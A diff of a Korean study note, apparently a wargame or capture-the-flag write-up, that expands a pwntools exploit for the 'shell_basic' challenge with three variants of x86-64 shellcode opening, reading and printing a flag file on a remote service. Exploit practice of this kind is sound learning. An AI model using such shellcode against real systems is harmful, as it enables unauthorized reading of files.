@@ -8,7 +8,10 @@ updated: 2026-12-01
 # 원본: https://app.notion.com/p/shell_basic-429830f66e3d80a68fa7d5f03ae15a3d
 ---
 # Structure
+<empty-block/>
+![checksec](5e38e4ba84.png)
 # Vuln
+<empty-block/>
 # Exploit
 ```python
 from pwn import *
@@ -17,10 +20,35 @@ context.arch = 'amd64'
 
 # p = process('./shell_basic')
 p = remote(HOST, PORT)
+path = '/home/shell_basic/flag_name_is_loooooong'
 
-sc = shellcraft.open('/home/shell_basic/flag_name_is_loooooong', 0)
+# 방법 1
+sc = shellcraft.cat(path)
+
+# 방법 2
+sc = shellcraft.open(path, 0)
 sc += shellcraft.read('rax', 'rsp', 0x100)
 sc += shellcraft.write(1, 'rsp', 0x100)
+
+# 방법 3
+sc = f'''
+       {shellcraft.pushstr(path)}   /* 경로를 스택에 자동으로 맞춰서 push*/
+       mov rdi, rsp         /* open 1번째 인자 = 경로 포인터 */
+       xor esi, esi         /* flags=0 */
+       mov eax, 2           /* SYS_open */
+       syscall
+
+       mov rdi, rax         /* fd (open 반환값) */
+       mov rsi, rsp         /* buf */
+       mov edx, 0x100
+       xor eax, eax         /* SYS_read=0 */
+       syscall
+
+       mov edi, 1           /* stdout */
+       mov eax, 1           /* SYS_write=1 */
+       syscall
+'''
+
 shellcode = asm(sc)
 
 p.sendline(shellcode)
